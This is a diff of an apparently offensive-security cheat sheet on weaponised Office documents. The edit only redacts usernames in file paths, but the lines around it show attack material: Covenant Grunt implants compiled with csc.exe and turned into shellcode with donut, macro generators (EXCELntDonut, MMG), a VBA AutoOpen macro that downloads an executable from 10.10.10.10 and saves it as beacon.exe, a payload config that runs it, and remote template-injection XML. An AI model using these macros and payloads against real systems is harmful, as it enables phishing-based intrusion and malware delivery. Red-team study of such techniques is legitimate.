@@ -183,8 +183,8 @@ git clone https://github.com/FortyNorthSecurity/EXCELntDonut
 
 # Fork
 git clone https://github.com/d-sec-net/EXCELntDonut/blob/master/EXCELntDonut/drive.py
-C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe -platform:x64 -out:GruntHttpX64.exe C:\Users\User\Desktop\covenSource.cs 
-C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe -platform:x86 -out:GruntHttpX86.exe C:\Users\User\Desktop\covenSource.cs
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe -platform:x64 -out:GruntHttpX64.exe C:\Users\<USER>\Desktop\covenSource.cs 
+C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe -platform:x86 -out:GruntHttpX86.exe C:\Users\<USER>\Desktop\covenSource.cs
 donut.exe -a1 -o GruntHttpx86.bin GruntHttpX86.exe
 donut.exe -a2 -o GruntHttpx64.bin GruntHttpX64.exe
 usage: drive.py [-h] --x64bin X64BIN --x86bin X86BIN [-o OUTPUTFILE] [--sandbox] [--obfuscate]
@@ -531,7 +531,7 @@ DotNetToJScript.exeExampleAssembly.dll -l vba -o test.vba -c cactusTorch
 
 ### DOCM - MMG with Custom DL + Exec
 
-1. Custom Download in first Macro to "C:\\Users\\Public\\beacon.exe"
+1. Custom Download in first Macro to "C:\\Users\\<USER>\\beacon.exe"
 2. Create a custom binary execute using MMG
 3. Merge both Macro
 
@@ -547,7 +547,7 @@ python MMG.py configs/generic-cmd.json malicious.vba
  "encodedvars":  {},
  "vars":  [],
  "evasion":  ["encoder"],
- "payload": "cmd.exe /c C:\\Users\\Public\\beacon.exe"
+ "payload": "cmd.exe /c C:\\Users\\<USER>\\beacon.exe"
 }
 ```
 
@@ -569,12 +569,12 @@ Failed:
 End Function
 
 Sub AutoOpen()
-    DownloadFileA "http://10.10.10.10/macro.exe", "C:\\Users\\Public\\beacon.exe"
+    DownloadFileA "http://10.10.10.10/macro.exe", "C:\\Users\\<USER>\\beacon.exe"
 End Sub
 
 
 Sub Auto_Open()
-    DownloadFileA "http://10.10.10.10/macro.exe", "C:\\Users\\Public\\beacon.exe"
+    DownloadFileA "http://10.10.10.10/macro.exe", "C:\\Users\\<USER>\\beacon.exe"
 End Sub
 ```
 
@@ -702,7 +702,7 @@ End Sub
 
 ```xml
 <?xml version="1.0" encoding="UTF-8" standalone="yes"?>
-<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="file:///C:\Users\mantvydas\AppData\Roaming\Microsoft\Templates\Polished%20resume,%20designed%20by%20MOO.dotx" TargetMode="External"/></Relationships>
+<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="file:///C:\Users\<USER>\AppData\Roaming\Microsoft\Templates\Polished%20resume,%20designed%20by%20MOO.dotx" TargetMode="External"/></Relationships>
 ```
 
 ```xml
